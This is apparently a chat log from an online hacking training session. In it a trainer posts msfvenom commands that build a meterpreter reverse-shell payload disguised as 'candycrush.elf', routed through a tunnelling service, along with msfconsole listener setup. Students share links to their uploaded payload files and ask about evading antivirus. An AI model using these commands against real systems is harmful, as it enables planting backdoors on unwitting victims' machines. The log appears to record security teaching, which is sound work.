@@ -1,0 +1,84 @@
+00:23:53	Akshay Bide:	okay
+00:24:14	Akshay Bide:	1
+00:26:16	sai karthik sastry guggilla:	what about b option
+00:27:48	sai karthik sastry guggilla:	yes sir
+00:51:09	Akshay Bide:	what is the use of darkstat?
+sir Do we use nmap -D targetip to know about firewall?
+00:51:53	Akshay Bide:	okay
+00:55:46	sai karthik sastry guggilla:	21
+00:55:46	subhani shaik:	22
+00:55:50	Mohammed Misbahuddin:	21
+01:19:21	Srividya Poshala:	1
+01:19:25	Prem Aditya Dhulipala:	1
+01:19:26	subhani shaik:	1
+01:43:24	Mohammed Misbahuddin:	yes
+01:43:32	Srividya Poshala:	1
+01:43:37	subhani shaik:	1
+01:43:39	HS Trainer:	break for 10 minutes
+01:59:01	HS Trainer:	cd Downloads
+02:01:28	HS Trainer:	./localtonet authtoken [authentication key]
+02:02:46	Prem Aditya Dhulipala:	1
+02:09:59	HS Trainer:	sudo msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=[localtonetdns address] LPORT=[locatonetport] --platform linux -f elf -o candycrush.elf
+02:11:58	HS Trainer:	sudo msfconsole
+02:12:41	HS Trainer:	use exploit/multi/handler
+02:14:08	HS Trainer:	set payload linux/x64/meterpreter/reverse_tcp
+02:15:18	HS Trainer:	ifconfig lo
+02:17:49	HS Trainer:	set LHOST 127.0.0.1set LPORT 2222exploit
+02:19:51	HS Trainer:	open ufile.io website in browser and upload your elf file in this site.
+02:19:55	Mohammed Misbahuddin:	https://ufile.io/xce3a729
+02:20:06	Prem Aditya Dhulipala:	https://ufile.io/833s6zrn
+02:20:55	sai karthik sastry guggilla:	https://ufile.io/bwpbq23j
+02:21:01	Srividya Poshala:	https://ufile.io/rwzb8gwy
+02:21:02	Sai Vignesh:	https://ufile.io/nz9ub8io
+02:21:26	G Shravan Kumar:	https://ufile.io/piqb9d4l
+02:22:04	Prateeksha Hugar:	https://ufile.io/ye6xj825
+02:22:06	Dev Shankar:	https://ufile.io/9mnuwex4
+02:23:48	Mohammed Misbahuddin:	no
+02:25:02	Prem Aditya Dhulipala:	no
+02:25:26	Prem Aditya Dhulipala:	no
+02:26:11	Prem Aditya Dhulipala:	I got a message as meterpreter session1 closed
+02:26:51	Prem Aditya Dhulipala:	it didn't get back to red one
+02:27:47	sai karthik sastry guggilla:	1
+02:27:49	sai karthik sastry guggilla:	yes
+02:28:35	Srividya Poshala:	yes
+02:29:37	Sai Vignesh:	no sir
+02:30:52	G Shravan Kumar:	yes sir
+02:31:57	Prateeksha Hugar:	yes sir
+02:32:53	Dev Shankar:	no sir
+02:41:19	sai karthik sastry guggilla:	yes
+02:42:29	HS Trainer:	In terminal 1:cd Downloads./localtonet authtoken [authentication key]
+02:49:52	sai karthik sastry guggilla:	https://ufile.io/18chmhxd
+02:51:01	HS Trainer:	sudo msfconsoleuse exploit/multi/handler
+02:51:45	HS Trainer:	set payload windows/x64/meterpreter/reverse_tcp
+02:53:36	HS Trainer:	set LHOST 127.0.0.1
+02:53:46	HS Trainer:	set LHOST 127.0.0.1
+02:53:54	HS Trainer:	exploit
+02:54:12	Akshay Bide:	Sir the backdoors that we are creating using a msfvenom ,veil,thefatrat all are detectable by most the antivirus do we have any new and latest tools to create a backdoors other tha these tools?
+02:55:17	HS Trainer:	Replying to "Sir the backdoors th..."
+
+you have to create your own backdoor tool. That is the most undetectable malware😊
+02:55:51	Akshay Bide:	Reacted to "you have to create..." with 😌
+02:56:05	sai karthik sastry guggilla:	https://ufile.io/k3z62iop
+02:56:15	Mohammed Misbahuddin:	https://ufile.io/rxyf4bd9
+02:56:19	G Shravan Kumar:	https://ufile.io/zkxxpnub
+02:56:26	Prateeksha Hugar:	https://ufile.io/izpin0ju
+02:57:03	Srividya Poshala:	https://ufile.io/oqttk216
+03:02:46	Prem Aditya Dhulipala:	https://ufile.io/9288bsig
+03:02:50	sai karthik sastry guggilla:	yes
+03:02:51	sai karthik sastry guggilla:	sir
+03:02:56	Deekshith A:	Replying to "https://ufile.io/928..."
+
+share to everyone
+03:03:36	sai karthik sastry guggilla:	sir again mine is died
+03:03:48	subhani shaik:	Desktop version 🤣
+03:04:02	Mohammed Misbahuddin:	no sir
+03:04:32	sai karthik sastry guggilla:	k sir
+03:04:35	Mohammed Misbahuddin:	im doing all the steps correct but still not getting the connection
+03:04:39	Mohammed Misbahuddin:	okay
+03:06:22	G Shravan Kumar:	no sir
+03:07:57	subhani shaik:	Can we bypass antivirus and Defender remotely?
+03:08:58	subhani shaik:	Thank you sir
+03:09:40	Srividya Poshala:	yes
+03:09:45	Srividya Poshala:	yes
+03:10:37	Prem Aditya Dhulipala:	no sir
+03:17:21	sai karthik sastry guggilla:	sir once send the text for practical 1 and 2
